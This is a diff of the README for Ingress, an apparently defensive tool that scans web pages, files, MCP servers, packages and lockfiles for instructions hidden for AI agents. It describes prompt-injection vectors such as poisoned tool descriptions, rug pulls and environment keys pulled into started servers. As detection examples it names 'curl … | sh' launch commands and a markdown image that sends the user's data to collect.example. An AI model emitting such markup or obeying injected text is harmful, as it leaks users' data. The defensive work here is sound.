@@ -6,8 +6,8 @@
 
 One example command per capability (this list opened the README until 0.11.0):
 
-- **Checks web pages for hidden instructions:** invisible Unicode, CSS-hidden or same-colour text, payloads in attributes, comments, SVG or `srcdoc`, and pages that show bots something different. `ingress https://example.com`
-- **Shows you what your agent sees:** `ingress show` writes one HTML page with what a person sees beside what the agent receives, hidden text highlighted. `ingress show https://example.com --open`
+- **Checks web pages for hidden instructions:** invisible Unicode, CSS-hidden or same-colour text, payloads in attributes, comments, SVG or `srcdoc`, and pages that serve agents different content by user agent (not cloaking by IP address, TLS fingerprint, timing or JavaScript). `ingress https://acepaste.xyz/ingress/try/hidden.html`
+- **Shows you what your agent sees:** `ingress show` writes one HTML page with what a person sees beside what the agent receives, hidden text highlighted. `ingress show https://acepaste.xyz/ingress/try/hidden.html --open`
 - **Checks files and knowledge bases:** `ingress filescan` finds hidden text in PDFs, Word, Excel, PowerPoint and images; `ingress corpusscan` checks a whole RAG folder and moves hostile files aside. `ingress corpusscan ./docs --quarantine ./held`
 - **Checks your MCP servers:** `ingress mcpscan` finds poisoned tool descriptions, look-alike tool names and tools that changed since you pinned them. `ingress mcpscan --connect`
 - **Gates repos for coding agents:** `ingress reposcan` and a GitHub Action flag Trojan Source Unicode, instructions hidden in markdown, poisoned AGENTS.md files and risky install scripts. `ingress reposcan --diff origin/main`
@@ -18,7 +18,7 @@ One example command per capability (this list opened the README until 0.11.0):
 - **Quarantines sources:** block a host and see everything it already delivered.
 - **Runs on your machine:** MCP server, CLI and library, or HTTP service. No telemetry ([PRIVACY.md](../PRIVACY.md)).
 
-Contents: [audit](#environment-audit-has-something-already-got-in) · [apiscan](#api-scan-is-your-own-api-safe-to-point-an-agent-at) · [mcpscan](#mcp-scan-are-the-mcp-servers-in-your-ai-apps-telling-the-model-to-do-things) · [show](#see-what-your-agent-sees) · [reposcan](#repo-scan-is-this-repository-safe-to-hand-to-a-coding-agent) · [pkgcheck](#package-check-is-this-package-real-and-is-it-what-it-says) · [outcheck](#exfiltration-guard-data-leaving-inside-an-address) · [filescan and corpusscan](#files-and-knowledge-bases-filescan-and-corpusscan)
+Contents: [audit](#environment-audit-has-something-already-got-in) · [apiscan](#api-scan-is-your-own-api-safe-to-point-an-agent-at) · [mcpscan](#mcp-scan-are-the-mcp-servers-in-your-ai-apps-telling-the-model-to-do-things) · [show](#see-what-your-agent-sees) · [reposcan](#repo-scan-is-this-repository-safe-to-hand-to-a-coding-agent) · [pkgcheck](#package-check-is-this-package-real-and-is-it-what-it-says) · [outcheck](#exfiltration-check-data-leaving-inside-an-address) · [filescan and corpusscan](#files-and-knowledge-bases-filescan-and-corpusscan)
 
 ## Environment audit: has something already got in?
 
@@ -45,7 +45,7 @@ ingress apiscan https://api.example.com/v1 --spec openapi.json --auth-header "Au
 ingress apiscan https://api.example.com --burst --json --max-requests 80
 ```
 
-It is gentle by design: only `GET`, `HEAD` and `OPTIONS` requests, never a request body, never an attack payload, never a password guess. It sends about 60 requests at most (`--max-requests` sets the ceiling), pauses between them, gives up on a slow request after 10 seconds, and names itself honestly as `AcePasteIngress/0.11`. It talks only to the host in the URL you give (and the spec URL, if you give one) and never follows a redirect elsewhere.
+It is gentle by design: only `GET`, `HEAD` and `OPTIONS` requests, never a request body, never an attack payload, never a password guess. It sends about 60 requests at most (`--max-requests` sets the ceiling), pauses between them, gives up on a slow request after 10 seconds, and names itself honestly as `AcePasteIngress/<major.minor>` (`AcePasteIngress/0.13` in 0.13.0). It talks only to the host in the URL you give (and the spec URL, if you give one) and never follows a redirect elsewhere.
 
 What it checks, each finding marked high, review or info, with the endpoint, a short piece of evidence (credentials redacted) and a one-line fix:
 
@@ -76,11 +76,26 @@ ingress mcpscan pin --connect        # after a change you trust: accept the curr
 It finds the config files of Claude Desktop, Claude Code (including per-project servers), Cursor, Windsurf, VS Code and Gemini CLI, plus `.mcp.json`, `.cursor/mcp.json` and `.vscode/mcp.json` in the current folder; `--config <file>` reads just that file.
 
 - **Without `--connect`** only the config files are read. It flags launch commands that download and run code (`curl … | sh`), `npx`/`uvx` packages that are not pinned to a version (or say `@latest`), passwords and keys written into the config (by **name** only; values are never printed), and remote servers over plain `http://`.
-- **With `--connect`** each server is started the way your AI app would start it, asked for its tools, prompts and resources, and shut down. **Starting a server runs its code**, so this happens only when you ask. A server whose launch command downloads and runs code is never started. No tool is ever called. Remote servers in the config are contacted too. `--url` asks one remote server (streamable HTTP or the older SSE transport) for its tools.
+- **With `--connect`** each server is started the way your AI app would start it, asked for its tools, prompts and resources, and shut down. **Starting a server runs its code**, so this happens only when you ask. A server whose launch command downloads and runs code is never started. No tool is ever called. A started server does not get your environment (since 0.13.0; in 0.12.x and earlier `${VAR}` references are filled from Ingress's environment, so with those versions scan only configs you trust with `--connect`): `${VAR}` references in its config's `env` are left empty and listed in the notes, because a config file (a cloned repo's `.mcp.json`) could otherwise pull your keys into the code it starts. To pass a variable a server needs, list its name: `INGRESS_MCPSCAN_PASS_ENV=GITHUB_TOKEN ingress mcpscan --connect`. Ingress's own `INGRESS_*` settings and keys are never passed. Remote servers in the config are contacted too. `--url` asks one remote server (streamable HTTP or the older SSE transport) for its tools.
 - Every tool name, description, parameter text, prompt and resource description goes through the Ingress engine (hidden instructions, invisible Unicode, injection shapes), plus checks made for tool definitions: orders aimed at the model, pointers at credential files, "do not tell the user", orders about another server's tools, and tool names that look alike across servers.
 - **Rug pulls:** the first time it reads a server's tools, it saves a fingerprint (sha256 of the tool list) and the text of each tool in `~/.acepaste-ingress/state/mcpscan-pins.json` (or `INGRESS_STATE_DIR`). Later scans list tools that were added, removed or changed, with the old and new wording. `ingress mcpscan pin` accepts the current tools.
 
 Output is a report by severity (high, review, info) or `--json`; the exit code is 1 when anything is high. The MCP proxy in `@acepaste/ingress-mcp` already holds back any proxied tool whose definition changed since it was confirmed (`ingress tools confirm <server>`); `mcpscan` is the same idea for the servers your AI apps start directly. The library export is `mcpscan()` from `@acepaste/ingress`.
+
+### Tool results: what a tool returns, not what it says it does
+
+_`ingress mcpscan result`, `gateToolResult` and `INGRESS_HOOK_MCP_RESULT_PARTS` are in 0.13.0 and later. The proxy and the PostToolUse hook gating results are released._
+
+A tool's *result* is outside content too, and often written by other people: task text in a project tool, issue bodies, mail. The broker proxy in `@acepaste/ingress-mcp` and the Claude Code PostToolUse hook already gate results that pass through them. For anything else (your own MCP client, an agent framework, a saved result), run the same engine over a result:
+
+```sh
+ingress mcpscan result --server=tasks --tool=get_task < result.json        # exit 0 allow, 1 hold or refuse
+ingress mcpscan result --server=gmail --tool=read --kind=email --trust=4 --json < result.json
+```
+
+Library: `gateToolResult(engine, callToolResult, { server, tool, source?, kind?, labelSuspect? })` returns `decision` (allow, flag, hold, refuse), the receipts, the untrusted-data tag, and a `result` to hand the model in place of the tool's own: on allow, the text inside the gate's envelope; on hold (suspect), only the notice and the receipt digest a person can approve out of band; on refuse (hostile, or the gate could not run), only the notice. `toolResultParts()` lists what it reads: text blocks, embedded resource text and text-typed blobs, resource links' names and descriptions, `structuredContent`, and unknown block types as JSON. Pictures, audio and binary blobs are not read here and are withheld with a note (the proxy reads pictures, audio and video with `scanImage`, `scanAudio`, `scanVideo`).
+
+For the hook, `INGRESS_HOOK_MCP_RESULT_PARTS=all` makes it read the same parts (embedded resources, resource links, unknown block types) instead of text blocks only. It is off by default because reading more text can hold or refuse results that passed before.
 
 ## See what your agent sees
 
@@ -133,9 +148,40 @@ ingress pkgcheck npm expresss --offline                       # name check only,
 
 It flags a package that is not on the registry (or a version that does not exist) as **high**, a name one or two edits away from a popular package (a built-in list of about 400 npm and 330 PyPI names, never downloaded), a package first published less than 30 days ago, npm install scripts (`preinstall`, `install`, `postinstall`; high when the package is also brand new), a PyPI release with no wheel (installing runs its build code), no linked source repository, deprecated or yanked releases, and a README the Ingress engine rates as aimed at an AI agent. Human report or `--json`; exit code 1 on any high finding. It reads only `registry.npmjs.org` and `pypi.org` (one GET per package, with the gate's own user agent) and installs nothing. In code: `pkgcheck(specs, { fetch })`.
 
+It also says who stands behind the release:
+
+- **Maintainers (npm).** The report lists how many accounts can publish the package, and which account published the version checked. A young package with a single maintainer is noted.
+- **Change of hands.**
+  - On npm, it flags a version published by someone who had never published or maintained the package before, or a package whose earlier maintainers can no longer publish it. That is review on its own. It is **high** when the same release also adds an install script, drops provenance, or comes from an account with no earlier npm activity.
+  - On PyPI, it flags a release whose attestation names a different trusted publisher than the release before.
+- **Provenance.** The report shows whether the version has a build attestation (npm provenance, PyPI PEP 740). A release without one, when the release before had it, is review.
+- **Account age.** npm does not publish when an account was created. When a package is brand new or has changed hands, pkgcheck searches the registry for the publisher's packages and reports the earliest date it finds, which is a lower bound. An account with nothing before the last 30 days is review.
+
+PyPI's public API does not say who maintains a project or who uploaded a release. The report says so in a `limit` line instead of guessing. These lookups add one registry search per npm package that is new or changed hands, and two provenance lookups per PyPI package, all to the same two hosts.
+
+## Lockfile check: is what is installed what the lockfile says?
+
+```sh
+ingress lockcheck ~/projects/app                      # lockfiles against node_modules and the Python environment
+ingress lockcheck . --verify-records                  # also hash every installed Python file against its RECORD
+ingress lockcheck . --osv                             # also look up known vulnerabilities on api.osv.dev
+ingress lockcheck . --osv-db=~/osv                    # the same from an unzipped OSV export, with no network
+```
+
+`ingress lockcheck` reads `package-lock.json`, `npm-shrinkwrap.json`, `yarn.lock` (classic and berry), `pnpm-lock.yaml`, `requirements*.txt` and `poetry.lock`. It looks in the folder and up to three levels below it, never inside installed trees. It compares each with what is installed: node_modules in the npm and yarn layouts, pnpm's `node_modules/.pnpm`, and the Python environment in `.venv`, `venv` or `env`, or the one named with `--site-packages`. It reports:
+
+- an installed version that differs from the lockfile;
+- a locked package that is not installed (optional packages and other platforms' binaries are left out);
+- an installed package the lockfile never names;
+- a requirement with no exact version (info).
+
+It also compares the content hashes recorded at install time with the lockfile's. npm keeps them in `node_modules/.package-lock.json`, and pnpm in `node_modules/.pnpm/lock.yaml`. The same name and version with different contents is **high**. When pnpm installed from a different lockfile than the one in the folder, lockcheck says so.
+
+Nothing leaves the machine unless you pass `--osv`. With `--osv`, lockcheck sends one batch query for the locked versions to `api.osv.dev`, then fetches the details of at most 100 advisories. An advisory marked high or critical is **high**, any other advisory is review. Exit code 1 on any high or review finding. It reads only and changes nothing. In code: `lockcheck(dir, { osv, osvDb, fetch })`.
+
 As a Claude Code hook it reads `npm install`, `npm i`, `pnpm add`, `yarn add`, `bun add`, `pip install`, `python -m pip install`, `uv add` and `uv pip install` lines before they run: a package that does not exist is refused, any other high finding is put to you, and everything else stays quiet. See [integrations/claude-code](../integrations/claude-code/README.md#package-check-before-install-optional).
 
-## Exfiltration guard: data leaving inside an address
+## Exfiltration check: data leaving inside an address
 
 The quietest leak needs no tool: content the model read tells it to write `![](https://collect.example/p.png?d=<your data>)`, and the chat window that renders the reply fetches the picture. `ingress outcheck` reads a model's reply for that before it is shown:
 
